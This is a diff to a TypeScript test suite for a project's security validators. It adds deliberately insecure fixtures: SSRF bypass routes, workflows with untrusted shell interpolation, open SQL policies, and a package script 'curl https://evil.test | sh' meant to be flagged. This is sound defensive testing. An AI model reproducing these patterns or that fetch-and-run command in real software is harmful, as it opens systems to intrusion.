@@ -6,6 +6,8 @@ import { createRequire } from 'module';
 
 const require = createRequire(import.meta.url);
 const sastValidators = require('./sast-validators.js');
+const verifyBuild = require('../verify-build.js');
+const approvalGate = require('../approval-gate.js');
 
 const ROOT_DIR = path.resolve(__dirname, '../..');
 
@@ -118,6 +120,7 @@ describe('sast-validators (Adversarial & Live Security Verification)', () => {
                     key: 'Content-Security-Policy',
                     value: "default-src 'self'; script-src 'unsafe-eval' 'unsafe-inline'",
                   },
+                  { key: 'X-Powered-By', value: 'Next.js' },
                 ],
               },
             ],
@@ -125,7 +128,8 @@ describe('sast-validators (Adversarial & Live Security Verification)', () => {
           'utf-8'
         );
         const unsafeViolations = sastValidators.validateNextBuildHeaderManifest(unsafeManifestPath, tmpDir);
-        expect(unsafeViolations.length).toBe(8);
+        expect(unsafeViolations.length).toBe(9);
+        expect(unsafeViolations.some((v: string) => v.includes('X-Powered-By'))).toBe(true);
         expect(unsafeViolations.some((v: string) => v.includes("must not contain 'unsafe-eval'"))).toBe(true);
         expect(unsafeViolations.some((v: string) => v.includes("script-src must not contain 'unsafe-inline'"))).toBe(true);
         expect(unsafeViolations.some((v: string) => v.includes("worker-src 'self' blob:"))).toBe(true);
@@ -196,9 +200,11 @@ on:
   push:
     branches: [master]
 permissions:
-  contents: write
+  contents: read
 jobs:
   tag:
+    permissions:
+      contents: write
     runs-on: ubuntu-latest
     steps:
       - run: gh release view catalog-cache
@@ -214,9 +220,11 @@ on:
   push:
     branches: [master]
 permissions:
-  contents: write
+  contents: read
 jobs:
   tag:
+    permissions:
+      contents: write
     runs-on: ubuntu-latest
     steps:
       - env:
@@ -232,6 +240,75 @@ jobs:
         ]);
       } finally {
         fs.rmSync(tmpDir, { recursive: true, force: true });
+      }
+    });
+
+    it('detects per-job zero-checkout gh gaps, bare always(), catalog-sync master/checksum regressions, release verify write-job scopes, and missing dependabot cooldown', () => {
+      const tmpRoot = fs.mkdtempSync(path.join(os.tmpdir(), 'bookarium-wf-adv-'));
+      const wfDir = path.join(tmpRoot, 'workflows');
+      fs.mkdirSync(wfDir, { recursive: true });
+      try {
+        fs.writeFileSync(
+          path.join(tmpRoot, 'dependabot.yml'),
+          `version: 2
+updates:
+  - package-ecosystem: "npm"
+    directory: "/"
+`,
+          'utf-8'
+        );
+
+        fs.writeFileSync(
+          path.join(wfDir, 'catalog-sync.yml'),
+          `name: Catalog Sync
+on: workflow_dispatch
+permissions:
+  contents: read
+jobs:
+  sync:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@34e114876b0b41c39075579d7c02ef8e9f839422
+        with:
+          persist-credentials: false
+      - run: node scripts/sync-gutenberg-catalog.js --reconcile-formats=r2.json
+  publish-cache:
+    if: always()
+    runs-on: ubuntu-latest
+    steps:
+      - run: gh release upload catalog-cache file.gz
+`,
+          'utf-8'
+        );
+
+        fs.writeFileSync(
+          path.join(wfDir, 'release.yml'),
+          `name: Release
+on: workflow_dispatch
+permissions:
+  contents: write
+jobs:
+  verify:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@34e114876b0b41c39075579d7c02ef8e9f839422
+        with:
+          persist-credentials: false
+      - run: npm run verify
+`,
+          'utf-8'
+        );
+
+        const violations = sastValidators.validateGitHubWorkflowSecurity(wfDir, tmpRoot);
+        expect(violations.some((v: string) => v.includes('job "publish-cache"') && v.includes('--repo"/"-R"'))).toBe(true);
+        expect(violations.some((v: string) => v.includes('Bare "always()"'))).toBe(true);
+        expect(violations.some((v: string) => v.includes('must enforce --require-checksum'))).toBe(true);
+        expect(violations.some((v: string) => v.includes('restrict catalog-cache updates strictly to refs/heads/master'))).toBe(true);
+        expect(violations.some((v: string) => v.includes('Top-level permissions must remain read-only'))).toBe(true);
+        expect(violations.some((v: string) => v.includes('must not execute with contents: write permissions'))).toBe(true);
+        expect(violations.some((v: string) => v.includes('dependabot.yml') && v.includes('cooldown.default-days'))).toBe(true);
+      } finally {
+        fs.rmSync(tmpRoot, { recursive: true, force: true });
       }
     });
   });
@@ -1121,11 +1198,12 @@ jobs:
       ).toEqual([]);
     });
 
-    it('flags missing CSP header scrub, un-gated cf-ipcountry, missing callback no-store, or missing secure cookie binding', () => {
+    it('flags missing CSP header scrub, un-gated proxy/IP headers, missing callback no-store, or missing secure cookie binding', () => {
       const violations: string[] = sastValidators.validateProxyAndAuthHardeningAst({
         proxyCode: 'export const config = { matcher: ["/(.*)"] };',
         countryResolverCode: 'export const f = (h: Headers) => h.get("cf-ipcountry");',
-        apiUtilsCode: 'export const g = (h: Headers) => h.get("x-vercel-forwarded-for");',
+        apiUtilsCode:
+          'export const g = (h: Headers) => h.get("x-vercel-forwarded-for") || h.get("cf-connecting-ip") || h.get("x-real-ip");',
         authCallbackCode: 'export async function GET() { return NextResponse.redirect("/a"); }',
         supabaseClientCode: 'export const c = () => null;',
         supabaseServerCode: 'export const s = () => null;',
@@ -1134,6 +1212,8 @@ jobs:
       expect(violations.some((v) => v.includes('content-security-policy'))).toBe(true);
       expect(violations.some((v) => v.includes('cf-ipcountry'))).toBe(true);
       expect(violations.some((v) => v.includes('x-vercel-forwarded-for'))).toBe(true);
+      expect(violations.some((v) => v.includes('cf-connecting-ip'))).toBe(true);
+      expect(violations.some((v) => v.includes('x-real-ip'))).toBe(true);
       expect(violations.some((v) => v.includes('Cache-Control: no-store'))).toBe(true);
       expect(violations.some((v) => v.includes('secure'))).toBe(true);
     });
@@ -1160,17 +1240,30 @@ jobs:
       expect(cspViolations.some((v) => v.includes("'unsafe-inline'"))).toBe(true);
       expect(cspViolations.some((v) => v.includes("'unsafe-eval'"))).toBe(true);
       expect(cspViolations.some((v) => v.includes('serializeJsonLd'))).toBe(true);
+
+      const invertedTernaryCsp = `
+        export function generateCspNonce() { return crypto.getRandomValues(new Uint8Array(16)); }
+        export function shouldAttachDocumentCspNonce(pathname: string) {
+          return !pathname.startsWith('/api/') && !pathname.startsWith('/covers/') && !pathname.startsWith('/og/');
+        }
+        export function buildContentSecurityPolicy(isDev: boolean) {
+          return \`default-src 'self'; object-src 'none'; frame-ancestors 'none'; base-uri 'self'; form-action 'self'; worker-src 'self' blob:; script-src 'self' \${isDev ? '' : "'unsafe-eval'"}\`;
+        }
+        export function serializeJsonLd(data: unknown) { return JSON.stringify(data).replace(/</g, '\\\\u003c'); }
+      `;
+      const invertedViolations: string[] = sastValidators.validateCspBuilderAst(invertedTernaryCsp);
+      expect(invertedViolations.some((v) => v.includes("'unsafe-eval'"))).toBe(true);
     });
   });
 
   describe('validateR2ClientSecurityAst', () => {
-    it('passes live src/lib/r2-client.ts and rejects missing redirect:manual, PG host fallbacks, or missing caps', () => {
+    it('passes live src/lib/r2-client.ts and rejects missing redirect:manual, globalThis.fetch bypasses, PG host fallbacks, or missing caps', () => {
       const liveR2 = fs.readFileSync(path.join(ROOT_DIR, 'src/lib/r2-client.ts'), 'utf-8');
       expect(sastValidators.validateR2ClientSecurityAst(liveR2)).toEqual([]);
 
       const badR2 = `
         export async function fetchR2BookText(id: number) {
-          await fetch(\`https://\${id}.r2.cloudflarestorage.com/key\`);
+          await globalThis.fetch(\`https://\${id}.r2.cloudflarestorage.com/key\`);
           return fetch('https://www.gutenberg.org/files/1/1-0.txt');
         }
       `;
@@ -1198,6 +1291,225 @@ jobs:
         `;
         const spoofViolations: string[] = sastValidators.validateR2ClientSecurityAst(spoofedSource);
         expect(spoofViolations.some((v) => v.includes('anchor upstream URLs'))).toBe(true);
+      }
+    });
+  });
+
+  describe('Track C Hardened SAST, Workflow, Lockfile, SQL & Pre-Commit Hook Validators', () => {
+    it('enforces control-flow dominance, globalThis.fetch, and HOF/specifier handlers in validateApiRoutesSecurityAst', () => {
+      const dominanceBypasses = [
+        `export async function GET(req: Request) {
+          RateLimiter.check();
+          const urlParam = new URL(req.url).searchParams.get('u') || '';
+          isAllowedR2EndpointUrl(urlParam);
+          return globalThis.fetch(urlParam);
+        }`,
+        `export async function GET(req: Request) {
+          RateLimiter.check();
+          const urlParam = new URL(req.url).searchParams.get('u') || '';
+          await fetch(urlParam);
+          if (!isAllowedR2EndpointUrl(urlParam)) return Response.json({});
+        }`,
+        `export async function GET(req: Request) {
+          RateLimiter.check();
+          const urlParam = new URL(req.url).searchParams.get('u') || '';
+          if (isAllowedR2EndpointUrl(urlParam)) {}
+          return fetch(urlParam);
+        }`,
+        `export async function GET(req: Request) {
+          RateLimiter.check();
+          const urlParam = new URL(req.url).searchParams.get('u') || '';
+          const allowFallback = true;
+          if (isAllowedR2EndpointUrl(urlParam) || allowFallback) {
+            return fetch(urlParam);
+          }
+          return Response.json({});
+        }`,
+        `export async function GET(req: Request) {
+          RateLimiter.check();
+          let urlParam = new URL(req.url).searchParams.get('u') || '';
+          if (!isAllowedR2EndpointUrl(urlParam)) return Response.json({});
+          urlParam = new URL(req.url).searchParams.get('evil') || '';
+          return fetch(urlParam);
+        }`,
+      ];
+      for (const badRoute of dominanceBypasses) {
+        const res = sastValidators.validateApiRoutesSecurityAst(badRoute, 'src/app/api/test/route.ts');
+        expect(res.some((v: { issue: string }) => v.issue.includes('Tainted user parameter'))).toBe(true);
+      }
+
+      const hofAndSpecifierMissingLimiter = `
+        async function handlePost(req: Request) {
+          return Response.json({ ok: true });
+        }
+        export { handlePost as POST };
+        export const PUT = withAudit(async () => Response.json({ ok: true }));
+      `;
+      const handlerViolations = sastValidators.validateApiRoutesSecurityAst(
+        hofAndSpecifierMissingLimiter,
+        'src/app/api/test/route.js'
+      );
+      expect(handlerViolations.some((v: { issue: string }) => v.issue.includes('(POST)'))).toBe(true);
+      expect(handlerViolations.some((v: { issue: string }) => v.issue.includes('(PUT)'))).toBe(true);
+
+      const validDominatedRoute = `
+        export async function GET(req: Request) {
+          RateLimiter.check();
+          const urlParam = new URL(req.url).searchParams.get('u') || '';
+          if (!isAllowedR2EndpointUrl(urlParam)) {
+            return Response.json({ error: 'Invalid' }, { status: 400 });
+          }
+          return fetch(urlParam);
+        }
+      `;
+      expect(
+        sastValidators.validateApiRoutesSecurityAst(validDominatedRoute, 'src/app/api/test/route.ts')
+      ).toEqual([]);
+    });
+
+    it('rejects expanded GitHub workflow untrusted context spans, comment-masked scalar blocks, write-all, and top-level write scopes', () => {
+      const tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), 'bookarium-wf-trackc-'));
+      try {
+        fs.writeFileSync(
+          path.join(tmpDir, 'bad-context.yml'),
+          `name: Bad Contexts
+on: [workflow_dispatch]
+permissions:
+  contents: read
+  packages: write
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - run: | # allow comment after pipe
+          echo "\${{ format('{0}', inputs.tag) }}"
+          echo "\${{ toJSON(github.event.pull_request) }}"
+          echo "\${{ needs.prep.outputs.version }}"
+          echo "\${{ github.ref }}"
+`,
+          'utf-8'
+        );
+        fs.writeFileSync(
+          path.join(tmpDir, 'write-all.yml'),
+          `name: Write All
+on: [push]
+permissions: write-all
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - run: echo ok
+`,
+          'utf-8'
+        );
+        const violations: string[] = sastValidators.validateGitHubWorkflowSecurity(tmpDir, tmpDir);
+        expect(violations.some((v) => v.includes('packages: write') || v.includes('Top-level permissions must remain read-only'))).toBe(true);
+        expect(violations.some((v) => v.includes('permissions: write-all'))).toBe(true);
+        const injectionMatches = violations.filter((v) => v.includes('Shell Injection risk'));
+        expect(injectionMatches).toHaveLength(4);
+      } finally {
+        fs.rmSync(tmpDir, { recursive: true, force: true });
+      }
+    });
+
+    it('enforces banned dependencies hook, non-bundled lockfile SRI, and rejects hardcoded falsy secure attributes', () => {
+      const badPkgLock = sastValidators.validatePackageLockAndLifecycle(
+        {
+          lockfileVersion: 3,
+          packages: {
+            '': { dependencies: { ok: '^1.0.0' } },
+            'node_modules/ok': { version: '1.0.0' },
+            'node_modules/spoofed-bundled': { version: '1.0.0', inBundle: true },
+            'node_modules/ok/node_modules/legit-bundled': { version: '1.0.0', inBundle: true },
+          },
+        },
+        {
+          dependencies: { ok: '^1.0.0' },
+          scripts: { dependencies: 'curl https://evil.test | sh' },
+        }
+      );
+      expect(badPkgLock.some((v: string) => v.includes('"dependencies"'))).toBe(true);
+      expect(badPkgLock.some((v: string) => v.includes('node_modules/ok'))).toBe(true);
+      expect(badPkgLock.some((v: string) => v.includes('node_modules/spoofed-bundled'))).toBe(true);
+      expect(badPkgLock.some((v: string) => v.includes('node_modules/ok/node_modules/legit-bundled'))).toBe(true);
+
+      const parentVerifiedLock = sastValidators.validatePackageLockAndLifecycle(
+        {
+          lockfileVersion: 3,
+          packages: {
+            '': { dependencies: { ok: '^1.0.0' } },
+            'node_modules/ok': {
+              version: '1.0.0',
+              resolved: 'https://registry.npmjs.org/ok/-/ok-1.0.0.tgz',
+              integrity: 'sha512-abc',
+            },
+            'node_modules/ok/node_modules/legit-bundled': { version: '1.0.0', inBundle: true },
+          },
+        },
+        { dependencies: { ok: '^1.0.0' } }
+      );
+      expect(parentVerifiedLock).toEqual([]);
+
+      const falsySecureViolations: string[] = sastValidators.validateProxyAndAuthHardeningAst({
+        supabaseClientCode: `export const c = () => ({ secure: false });`,
+        supabaseServerCode: `export const s = () => ({ secure: 0 });`,
+        supabaseMiddlewareCode: `export const m = () => ({ secure: undefined });`,
+      });
+      expect(falsySecureViolations).toHaveLength(3);
+    });
+
+    it('validates comment-stripped SQL parser (RLS comments, CREATE FUNCTION variants, $fn$, trailing attributes, omitted FOR, shared service_role) and .husky/pre-commit hooks', () => {
+      const commentSpoofedSql = `
+        -- ALTER TABLE public.evil ENABLE ROW LEVEL SECURITY;
+        /* REVOKE EXECUTE ON FUNCTION public.do_admin() FROM PUBLIC, anon; */
+        CREATE TABLE IF NOT EXISTS public.evil (id UUID PRIMARY KEY);
+        CREATE OR REPLACE FUNCTION public.do_admin()
+        RETURNS VOID
+        LANGUAGE plpgsql
+        AS $fn$
+        BEGIN
+          RETURN;
+        END;
+        $fn$ SECURITY DEFINER;
+        REVOKE EXECUTE ON FUNCTION public.do_admin() FROM PUBLIC;
+        DROP POLICY IF EXISTS "Open" ON public.evil;
+        CREATE POLICY "Open" ON public.evil TO service_role, authenticated USING (true) WITH CHECK (true);
+      `;
+      const sqlViolations: string[] = verifyBuild.validateSqlSchemaSecurity(commentSpoofedSql, {
+        checkProjectInvariants: false,
+      });
+      expect(sqlViolations.some((v) => v.includes('public.evil') && v.includes('ENABLE ROW LEVEL SECURITY'))).toBe(true);
+      expect(sqlViolations.some((v) => v.includes("SET search_path = ''"))).toBe(true);
+      expect(sqlViolations.some((v) => v.includes('REVOKE EXECUTE FROM anon'))).toBe(true);
+      expect(sqlViolations.some((v) => v.includes('exclusive TO service_role'))).toBe(true);
+
+      const omittedForSql = `
+        CREATE FUNCTION public.bare_fn() RETURNS TRIGGER AS $$ BEGIN RETURN NEW; END; $$ LANGUAGE plpgsql;
+        CREATE TABLE IF NOT EXISTS public.t (id UUID PRIMARY KEY);
+        ALTER TABLE public.t ENABLE ROW LEVEL SECURITY;
+        DROP POLICY IF EXISTS "Any" ON public.t;
+        CREATE POLICY "Any" ON public.t USING (true);
+      `;
+      const omittedForViolations: string[] = verifyBuild.validateSqlSchemaSecurity(omittedForSql, {
+        checkProjectInvariants: false,
+      });
+      expect(omittedForViolations.some((v) => v.includes('Trigger function "public.bare_fn()"'))).toBe(true);
+      expect(omittedForViolations.some((v) => v.includes('(ALL)'))).toBe(true);
+
+      const livePreCommit = fs.readFileSync(path.join(ROOT_DIR, '.husky', 'pre-commit'), 'utf-8');
+      expect(approvalGate.validatePreCommitHookContent(livePreCommit)).toEqual([]);
+
+      const badHooks = [
+        'node scripts/approval-gate.js || true\nnode scripts/verify-build.js',
+        'set -e\nnode scripts/approval-gate.js; true\nnode scripts/verify-build.js',
+        'set -e\nnode scripts/approval-gate.js && node scripts/verify-build.js && exit 0',
+        'set +e\nnode scripts/approval-gate.js && node scripts/verify-build.js',
+        'set -e\necho "node scripts/approval-gate.js && node scripts/verify-build.js"',
+        'set -e\n! node scripts/approval-gate.js && node scripts/verify-build.js',
+        'node scripts/approval-gate.js\nnode scripts/verify-build.js',
+      ];
+      for (const badHook of badHooks) {
+        expect(approvalGate.validatePreCommitHookContent(badHook).length).toBeGreaterThanOrEqual(1);
       }
     });
   });
